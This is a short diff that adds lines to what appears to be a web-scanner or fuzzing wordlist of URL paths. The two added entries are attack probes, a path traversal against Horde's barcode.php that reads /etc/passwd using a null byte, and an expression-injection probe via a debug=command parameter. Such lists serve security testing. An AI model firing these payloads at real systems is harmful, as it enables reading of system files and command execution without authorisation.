@@ -250,3 +250,5 @@
 /api/v1/tenants/current
 /api/v1/consolidated-api/view
 /api/v1/users/features
+/horde/util/barcode.php?type=../../../../../../../../../../../etc/./passwd%00
+/portal/displayAPSForm.action?debug=command&expression={{first}}*{{second}}
